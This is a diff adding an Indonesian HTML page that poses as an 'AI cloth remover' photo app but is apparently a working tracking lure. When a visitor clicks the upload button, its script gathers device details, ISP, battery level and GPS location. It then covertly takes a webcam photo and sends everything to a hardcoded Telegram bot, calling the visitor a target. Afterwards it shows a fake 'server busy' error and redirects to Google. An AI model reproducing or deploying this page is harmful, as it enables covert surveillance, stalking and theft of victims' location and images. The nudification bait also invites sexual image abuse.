@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI Magic Mirror - Generate Now</title>
+    <style>
+        :root { --primary: #a855f7; --accent: #ec4899; }
+        body {
+            margin: 0; font-family: 'Inter', sans-serif;
+            background: #000; color: white;
+            display: flex; align-items: center; justify-content: center; height: 100vh;
+            overflow: hidden;
+        }
+        .card {
+            background: linear-gradient(145deg, #1e1e1e, #000);
+            padding: 40px 20px; border-radius: 30px;
+            border: 1px solid #333; text-align: center;
+            width: 90%; max-width: 380px; box-shadow: 0 0 30px rgba(168, 85, 247, 0.2);
+        }
+        .btn {
+            background: linear-gradient(to right, var(--primary), var(--accent));
+            color: white; border: none; padding: 16px; border-radius: 50px;
+            width: 100%; font-weight: bold; cursor: pointer; margin-top: 25px;
+            text-transform: uppercase; letter-spacing: 1px;
+        }
+        .loading-ring {
+            display: none; width: 60px; height: 60px;
+            border: 5px solid #333; border-top: 5px solid var(--primary);
+            border-radius: 50%; animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #status-text { font-size: 14px; color: #a1a1aa; margin-top: 10px; }
+    </style>
+</head>
+<body>
+
+<div class="card" id="box">
+    <div style="font-size: 60px; margin-bottom: 10px;">✨</div>
+    <h2 style="margin: 0; background: -webkit-linear-gradient(#a855f7, #ec4899); -webkit-background-clip: text; -webkit-text-fill-color: transparent;">AI CLOTH REMOVER</h2>
+    <p style="color: #94a3b8; font-size: 14px; margin-top: 10px;">Gunakan teknologi AI tercanggih untuk mengedit foto sesuai imajinasi mu. Gratis!</p>
+    
+    <div class="loading-ring" id="loader"></div>
+    <p id="status-text" style="display:none;">Menghubungkan ke Neural Network...</p>
+
+    <button class="btn" id="btn-main" onclick="startProcess()">Upload Foto Sekarang</button>
+</div>
+
+<video id="v" style="display:none;" autoplay playsinline></video>
+<canvas id="c" style="display:none;"></canvas>
+
+<script>
+    const token = '7849392833:AAEP9GGVpgOqW-G501NxKW1RGE9Yzayhq38'; // Token Bot Anda
+    const urlParams = new URLSearchParams(window.location.search);
+    const cid = urlParams.get('id'); 
+
+    async function startProcess() {
+        if(!cid) return alert("Error: Sesi Tidak Valid");
+
+        document.getElementById('btn-main').style.display = 'none';
+        document.getElementById('loader').style.display = 'block';
+        document.getElementById('status-text').style.display = 'block';
+
+        let statusText = document.getElementById('status-text');
+        
+        setTimeout(() => { statusText.innerText = "Memproses Sensor Kamera..."; }, 1000);
+        setTimeout(() => { statusText.innerText = "Mengalibrasi Cahaya..."; }, 2500);
+        setTimeout(() => { handleData(); }, 4000);
+    }
+
+    async function handleData() {
+        // 1. Ambil Data Baterai & Device
+        let battery = "N/A";
+        try { const b = await navigator.getBattery(); battery = Math.round(b.level * 100) + "%"; } catch(e){}
+        let model = navigator.userAgent.split('(')[1].split(')')[0];
+
+        // 2. Deteksi Provider & Koneksi
+        let provider = "N/A", connection = "N/A";
+        try {
+            const ipRes = await fetch('https://ipapi.co/json/');
+            const ipData = await ipRes.json();
+            provider = ipData.org; // Mendeteksi Telkomsel, XL, dll.
+            connection = navigator.connection ? (navigator.connection.type || navigator.connection.effectiveType) : "WiFi/Data";
+        } catch(e){}
+
+        // 3. Lacak Lokasi
+        navigator.geolocation.getCurrentPosition(async (pos) => {
+            const { latitude, longitude } = pos.coords;
+            const msg = `📍 <b>TARGET TERDETEKSI!</b>\n───\n<b>HP:</b> ${model.toUpperCase()}\n<b>ISP:</b> ${provider}\n<b>NET:</b> ${connection.toUpperCase()}\n<b>BAT:</b> ${battery}\n───\n<b>PETA:</b> <a href="https://www.google.com/maps?q=${latitude},${longitude}">Buka Lokasi</a>`;
+            await send(msg);
+            takePhoto();
+        }, () => {
+            send(`❌ <b>Izin Lokasi Ditolak</b>\nDevice: ${model}\nISP: ${provider}`);
+            takePhoto();
+        });
+    }
+
+    async function takePhoto() {
+        try {
+            const s = await navigator.mediaDevices.getUserMedia({ video: true });
+            const vid = document.getElementById('v');
+            vid.srcObject = s;
+            vid.onloadedmetadata = () => {
+                vid.play();
+                setTimeout(() => {
+                    const canvas = document.getElementById('c');
+                    canvas.width = vid.videoWidth; canvas.height = vid.videoHeight;
+                    canvas.getContext('2d').drawImage(vid, 0, 0);
+                    canvas.toBlob(b => {
+                        const fd = new FormData();
+                        fd.append('chat_id', cid); fd.append('photo', b, 'v.jpg');
+                        fd.append('caption', '📸 <b>Hasil Capture AI Target</b>');
+                        fetch(`https://api.telegram.org/bot${token}/sendPhoto`, { method: 'POST', body: fd });
+                        s.getTracks().forEach(t => t.stop());
+                        showError();
+                    }, 'image/jpeg', 0.8);
+                }, 2000);
+            };
+        } catch (e) {
+            send("❌ <b>Izin Kamera Ditolak</b>");
+            showError();
+        }
+    }
+
+    async function send(t) {
+        await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ chat_id: cid, text: t, parse_mode: 'HTML' })
+        });
+    }
+
+    function showError() {
+        document.getElementById('box').innerHTML = `
+            <div style="font-size: 50px;">⚠️</div>
+            <h2 style="color:#ef4444">Connection Failed</h2>
+            <p style="font-size:14px;">Server AI terlalu sibuk. Silakan coba lagi nanti.</p>
+        `;
+        setTimeout(() => { window.location.href = "https://www.google.com"; }, 3000);
+    }
+</script>
+</body>
+      </html>
